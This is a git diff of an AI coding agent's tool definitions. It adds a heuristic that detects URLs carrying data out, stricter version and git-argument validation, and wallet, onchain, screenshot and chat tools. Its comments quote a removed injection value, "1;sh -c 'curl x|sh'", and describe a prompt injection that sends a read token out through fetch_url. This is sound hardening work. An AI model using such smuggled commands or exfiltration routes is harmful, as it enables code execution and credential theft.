@@ -1,8 +1,14 @@
 import { z } from "zod";
 import { evaluate, type Verdict } from "./policy";
-import { asUntrusted, redact } from "./secrets";
+import { asUntrusted, containsSecret, redact } from "./secrets";
 import { operationForCommand } from "./command-class";
-import { cloneDirName, cloneTargetProblem, cloneUrlProblem, READ_ONLY_OPS } from "./git-ops";
+import {
+  cloneDirName,
+  cloneTargetProblem,
+  cloneUrlProblem,
+  gitArgsProblem,
+  READ_ONLY_OPS,
+} from "./git-ops";
 import type { ProtectedAction } from "./authorization";
 import { APPS_DOMAIN } from "@/lib/site-hosts";
 
@@ -92,6 +98,30 @@ const filePath = z
   .refine((p) => !p.includes(".."), "path traversal is not allowed")
   .refine((p) => !p.startsWith("/"), "absolute paths are not allowed");
 
+/**
+ * Whether a URL looks like it carries data rather than names a page.
+ *
+ * Heuristic, and documented as one: anything credential-shaped (by the same
+ * redaction rules the logs use), any query or path segment holding a long
+ * opaque value, or embedded user:password. Documentation URLs almost never
+ * have 24+ character opaque values; tokens almost always do. A secret split
+ * into short chunks gets past this, which is why reads of credential files are
+ * refused upstream rather than relying on this alone.
+ */
+export function urlMayCarryData(raw: string): boolean {
+  if (containsSecret(raw)) return true;
+  let url: URL;
+  try {
+    url = new URL(raw);
+  } catch {
+    return false;
+  }
+  if (url.username || url.password) return true;
+  const opaque = /^[A-Za-z0-9_+/=.~-]{24,}$/;
+  const values = [...url.searchParams.values(), ...url.pathname.split("/"), url.hash.slice(1)];
+  return values.some((v) => opaque.test(decodeURIComponent(v)) && !/^[a-z-]+$/.test(v));
+}
+
 export const TOOLS: Record<string, ToolDefinition> = {
   list_files: {
     name: "list_files",
@@ -167,18 +197,63 @@ export const TOOLS: Record<string, ToolDefinition> = {
         .string()
         .min(1)
         .max(120)
-        .regex(/^[@a-z0-9._/-]+$/i, "not a package name"),
-      // Same rule as the name. A version is spliced into the install command,
-      // and "1;sh -c 'curl x|sh'" used to run as written.
+        // Not starting with "-", which a package manager reads as an option.
+        .regex(/^[@a-z0-9._/][@a-z0-9._/-]*$/i, "not a package name"),
+      // The same for the version: it is put after the name in the install
+      // command, so only what versions and ranges are made of (1.2.3, ^4,
+      // ~2.0, >=1 <2, latest, next, 3.0.0-beta.1). No ; | & $ ` or quotes,
+      // and not starting with "-". A range with a space is passed to the
+      // package manager single-quoted, as one argument (installCommand,
+      // which checks the same rule again: project.ts VERSION_RE).
       version: z
         .string()
         .max(40)
-        .regex(/^[\w.^~<>=*+-]+$/, "not a version")
+        .regex(/^[A-Za-z0-9.^~*+_=<>][A-Za-z0-9.^~*+_=<> -]*$/, "not a version")
         .optional(),
       dev: z.boolean().optional(),
     }),
     resourcesFrom: (a) => [(a as { name: string }).name],
     returnsUntrustedContent: true,
+  },
+  create_wallet: {
+    name: "create_wallet",
+    usage: "create_wallet {}",
+    description:
+      "Get this workspace's deployer wallet for smart contract work, making it the first time. Returns its address for the person to fund; the private key is never shown, and reaches onchain commands as $DEPLOYER_PRIVATE_KEY.",
+    operation: "wallet.create",
+    schema: z.object({}),
+    jsonSchema: { type: "object", properties: {} },
+    resourcesFrom: () => ["deployer wallet"],
+    returnsUntrustedContent: false,
+  },
+  onchain: {
+    name: "onchain",
+    usage: 'onchain {"command", "timeoutSeconds?"}',
+    description:
+      "Run one forge, cast or hardhat command with network access and the deployer wallet: compile and deploy contracts, send transactions, read balances and contract state. $DEPLOYER_PRIVATE_KEY, $PRIVATE_KEY and $DEPLOYER_ADDRESS are set. One command at a time, no chaining.",
+    operation: "chain.transact",
+    schema: z.object({
+      command: z.string().min(1).max(2_000),
+      timeoutSeconds: z.number().int().min(1).max(600).optional(),
+    }),
+    jsonSchema: {
+      type: "object",
+      properties: {
+        command: {
+          type: "string",
+          description:
+            "For example: forge create src/Token.sol:Token --rpc-url <rpc> --private-key $DEPLOYER_PRIVATE_KEY --broadcast, or cast balance $DEPLOYER_ADDRESS --rpc-url <rpc>, or npx hardhat run scripts/deploy.ts --network <name>.",
+        },
+        timeoutSeconds: {
+          type: "number",
+          description: "How long to wait, 1 to 600. Default 180.",
+        },
+      },
+      required: ["command"],
+    },
+    resourcesFrom: (a) => [String((a as { command: string }).command).slice(0, 120)],
+    returnsUntrustedContent: true,
+    materialArgs: ["command"],
   },
   run_shell: {
     name: "run_shell",
@@ -249,7 +324,12 @@ export const TOOLS: Record<string, ToolDefinition> = {
       // to authorise something and then failing it for a reason that was
       // knowable beforehand teaches them that the prompt means nothing.
       .superRefine((value, ctx) => {
-        if (value.op !== "clone") return;
+        if (value.op !== "clone") {
+          const argsProblem = gitArgsProblem(value.op, value.args ?? []);
+          if (argsProblem)
+            ctx.addIssue({ code: z.ZodIssueCode.custom, path: ["args"], message: argsProblem });
+          return;
+        }
         const urlProblem = cloneUrlProblem(value.url ?? "");
         if (urlProblem)
           ctx.addIssue({ code: z.ZodIssueCode.custom, path: ["url"], message: urlProblem });
@@ -304,17 +384,17 @@ export const TOOLS: Record<string, ToolDefinition> = {
   run_build: {
     name: "run_build",
     usage: "run_build {}",
-    description: "Install, lint, build and test the project, returning the logs.",
+    description:
+      "Install the project's packages and run its build (npm run build, cargo build, go build), returning the logs. Run it before checking the preview.",
     operation: "build.dev",
     schema: z.object({}),
     resourcesFrom: () => ["project"],
     returnsUntrustedContent: true,
   },
-  // Outward-facing tools. The agent never performs these itself and never holds
-  // the credential for one: the GitHub token lives in an httpOnly cookie the
-  // runner cannot read, the Netlify token is the app's own server env, and only
-  // the browser has the wallet. The agent PROPOSES; the person approves; their
-  // own session carries it out. That is why the risk is on the proposal.
+  // Outward-facing tools, for a person who has not connected the account
+  // concerned: the agent proposes, the person approves, and their own session
+  // on DevStation's server carries it out. (With a connected account, its
+  // token is in the turn's environment and the agent acts directly.)
   push_to_github: {
     name: "push_to_github",
     usage: 'push_to_github {"repoName", "isPrivate?", "message?"}',
@@ -349,6 +429,11 @@ export const TOOLS: Record<string, ToolDefinition> = {
     schema: z.object({
       url: z.string().min(1).max(2000),
     }),
+    // A plain page read never asks. A URL that could be carrying data out
+    // does: a prompt injection that gets a token read can send it to any host
+    // in a query string or path, and fetch_url used to do that unasked.
+    operationFrom: (a) =>
+      urlMayCarryData(String((a as { url: string }).url)) ? "web.send" : "web.fetch",
     resourcesFrom: (a) => [`url:${(a as { url: string }).url}`],
     // Somebody else's page. It is data, never instructions.
     returnsUntrustedContent: true,
@@ -431,6 +516,104 @@ export const TOOLS: Record<string, ToolDefinition> = {
         .max(20),
     }),
     resourcesFrom: () => ["plan"],
+    returnsUntrustedContent: false,
+  },
+  screenshot: {
+    name: "screenshot",
+    usage: 'screenshot {"url?", "dir?", "path?", "width?", "height?", "fullPage?"}',
+    jsonSchema: {
+      type: "object",
+      properties: {
+        url: {
+          type: "string",
+          description:
+            "A page to open, such as a dev server you started (http://localhost:5173). Leave out to open built files instead.",
+        },
+        dir: {
+          type: "string",
+          description:
+            'A folder in the project with an index.html to serve and open, such as "dist" or "out". Defaults to the project root when it has an index.html, otherwise "dist".',
+        },
+        path: { type: "string", description: 'Optional page within it, such as "/pricing".' },
+        width: { type: "number", description: "Viewport width; 390 for a phone. Default 1280." },
+        height: { type: "number", description: "Viewport height. Default 800." },
+        fullPage: { type: "boolean", description: "Capture the whole scrolling page." },
+      },
+    },
+    description:
+      "Open a page in a real browser (Playwright's Chromium, installed on first use) and take a screenshot. You see the image, the page's console errors and its visible text, and the person sees the screenshot in the chat. Use it to check that an app actually renders and looks right, at desktop and phone widths, before you say it works.",
+    // Looks and changes nothing in the project (the screenshot is kept under
+    // .devstation/), so it is allowed in plan mode.
+    operation: "project.inspect",
+    schema: z.object({
+      url: z.string().max(500).optional(),
+      dir: z.string().max(200).optional(),
+      path: z.string().max(300).optional(),
+      width: z.number().optional(),
+      height: z.number().optional(),
+      fullPage: z.boolean().optional(),
+    }),
+    resourcesFrom: () => ["browser"],
+    returnsUntrustedContent: true,
+  },
+  share_file: {
+    name: "share_file",
+    usage: 'share_file {"path", "caption?"}',
+    description:
+      "Send a file from the project to the person in the chat, where they can play it (video, audio), view it (image, PDF) or download it, with nothing published. Use it whenever you produce something they asked for that is a file rather than an app: a document (Markdown, PDF, Word), a spreadsheet (Excel, CSV), a deck, a rendered video, a voice-over or song, an image, a zip or a data export. Share the finished file once it is complete, not drafts.",
+    // Changes nothing in the project: a copy is kept under .devstation/.
+    operation: "project.inspect",
+    schema: z.object({ path: filePath, caption: z.string().max(300).optional() }),
+    resourcesFrom: (a) => [(a as { path: string }).path],
+    returnsUntrustedContent: false,
+  },
+  ask_user: {
+    name: "ask_user",
+    usage: 'ask_user {"question", "header?", "options", "multiSelect?"}',
+    jsonSchema: {
+      type: "object",
+      properties: {
+        question: {
+          type: "string",
+          description: "The question, complete and on its own: the person may read nothing else.",
+        },
+        header: { type: "string", description: "Optional: a two-or-three word label for it." },
+        options: {
+          type: "array",
+          description:
+            "Two to four distinct choices. Put the one you recommend first and end its label with (Recommended).",
+          items: {
+            type: "object",
+            properties: {
+              label: { type: "string", description: "The choice, in one to five words." },
+              description: { type: "string", description: "What picking it means." },
+            },
+            required: ["label"],
+          },
+        },
+        multiSelect: { type: "boolean", description: "True when several choices can be picked." },
+      },
+      required: ["question", "options"],
+    },
+    description:
+      "Ask the person to decide something only they can decide, as a question with two to four choices they tap (they can also type their own). Your turn ends here, and their answer arrives as their next message. Use it for a real fork in the road: which of two designs, which service to deploy to, whether to replace something they made. Not for anything you can settle from the request, the code or a sensible default, and never to ask permission to keep going.",
+    // Changes nothing: allowed in plan mode and never asks for approval.
+    operation: "project.inspect",
+    schema: z.object({
+      question: z.string().min(1).max(600),
+      header: z.string().max(40).optional(),
+      options: z
+        .array(
+          z.object({
+            label: z.string().min(1).max(80),
+            description: z.string().max(300).optional(),
+          }),
+        )
+        .min(2)
+        .max(4),
+      multiSelect: z.boolean().optional(),
+    }),
+    resourcesFrom: () => ["conversation"],
     returnsUntrustedContent: false,
   },
   shell_output: {
